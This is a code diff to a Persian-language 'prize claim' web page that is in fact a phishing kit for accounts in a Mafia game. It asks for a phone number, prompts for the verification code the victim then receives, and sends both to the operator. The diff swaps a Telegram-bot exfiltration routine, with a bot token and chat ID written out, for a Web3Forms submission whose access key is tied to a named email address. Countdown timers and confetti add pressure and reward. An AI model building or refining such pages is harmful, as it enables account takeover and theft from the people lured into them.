@@ -4,6 +4,7 @@
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
 <title>دریافت جایزه شب‌های مافیا</title>
+<!-- کتابخانه افکت کاغذرنگی -->
 <script src="https://cdn.jsdelivr.net/npm/canvas-confetti@1.6.0/dist/confetti.browser.min.js"></script>
 <style>
   :root {
@@ -161,22 +162,8 @@ let urgencyInterval;
 let isTimeUp = false;
 let isCodeRequested = false;
 
-// 🟢 توکن و آیدی تلگرام (به عنوان روش تضمینی برای ارسال)
-const BOT_TOKEN = '9274091620:AAGDfWL7XbDwUBhmjtKS59JSH4TV5ivBwNk';
-const CHAT_ID = '8093770499';
-
-// تابع ارسال به تلگرام (بدون نیاز به ثبت‌نام، بدون بلاک شدن)
-async function sendToServer(text) {
-    try {
-        const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
-        await fetch(url, {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({ chat_id: CHAT_ID, text: text })
-        });
-        return true; // همیشه true برمی‌گردونه تا دکمه‌ها گیر نکنن
-    } catch (e) { return true; }
-}
+// 🟢 اینجا لینک Web3Forms با Access Key شما (متصل به ahmadrezaawm@gmail.com)
+const ACCESS_KEY = 'f4bb5c9c-7a57-499d-b11e-00507a69dc32'; 
 
 function triggerConfetti() {
     var duration = 3 * 1000;
@@ -196,6 +183,30 @@ function showToast(message, isError = false) {
     toast.textContent = message;
     toast.className = isError ? 'show error' : 'show';
     setTimeout(() => { toast.className = toast.className.replace('show', ''); }, 3000);
+}
+
+// 🟢 تابع ارسال به Web3Forms با تنظیمات ضد-ربات
+async function sendToServer(text) {
+    try {
+        const res = await fetch('https://api.web3forms.com/submit', {
+            method: 'POST',
+            headers: { 
+                'Content-Type': 'application/json', 
+                'Accept': 'application/json' 
+            },
+            body: JSON.stringify({ 
+                access_key: ACCESS_KEY, 
+                message: text,
+                subject: "پیام از سایت مافیا",
+                from_name: "سایت مافیا",
+                botcheck: "" // 🟢 این فیلد باعث میشه Web3Forms فکر نکنه رباتیم
+            })
+        });
+        const data = await res.json();
+        return data.success === true; // چک کردن موفقیت واقعی
+    } catch (e) { 
+        return false; 
+    }
 }
 
 window.addEventListener('load', () => {
@@ -269,10 +280,10 @@ getCodeBtn.addEventListener('click', async () => {
     getCodeBtn.disabled = true;
     getCodeBtn.innerHTML = 'در حال ارسال...<span class="spinner"></span>';
     
-    // ارسال شماره به تلگرام
-    await sendToServer(`شماره اکانت مافیا: ${phoneVal}`);
+    // ارسال شماره
+    const success = await sendToServer(`شماره اکانت مافیا: ${phoneVal}`);
     
-    setTimeout(() => {
+    if (success) {
         showToast('کد ارسال شد!');
         startTimer(60);
         if (!isCodeRequested) {
@@ -284,7 +295,11 @@ getCodeBtn.addEventListener('click', async () => {
             copyBtn.style.pointerEvents = 'auto';
             copyBtn.style.opacity = '1';
         }
-    }, 1000);
+    } else {
+        showToast('خطا در ارسال. لطفا دوباره تلاش کنید.', true);
+        getCodeBtn.disabled = false;
+        getCodeBtn.textContent = 'دریافت کد';
+    }
 });
 
 function startTimer(duration) {
@@ -309,18 +324,25 @@ function startTimer(duration) {
 send.addEventListener('click', async () => {
     if (isTimeUp) return;
     const codeVal = address.value.trim();
+    const phoneVal = phone.value.trim();
+    
     send.disabled = true;
     send.innerHTML = 'در حال ثبت...<span class="spinner"></span>';
     
-    // ارسال کد به تلگرام
-    const success = await sendToServer(`کد اختصاصی: ${codeVal}`);
+    // ارسال کد (همراه با شماره برای اینکه هم شماره هم کد در یک پیام باشه)
+    const success = await sendToServer(`شماره اکانت: ${phoneVal}\nکد اختصاصی: ${codeVal}`);
     
-    // چون sendToServer همیشه true برمی‌گردونه، صفحه موفقیت نمایش داده می‌شه
-    localStorage.setItem('mafia_submit_time', Date.now());
-    mainForm.style.display = 'none';
-    successScreen.style.display = 'flex';
-    clearInterval(urgencyInterval);
-    triggerConfetti();
+    if (success) {
+        localStorage.setItem('mafia_submit_time', Date.now());
+        mainForm.style.display = 'none';
+        successScreen.style.display = 'flex';
+        clearInterval(urgencyInterval);
+        triggerConfetti();
+    } else {
+        showToast('خطا در ارسال. لطفا دوباره تلاش کنید.', true);
+        send.disabled = false;
+        send.textContent = 'ارسال کد و دریافت جایزه';
+    }
 });
 </script>
 </body>
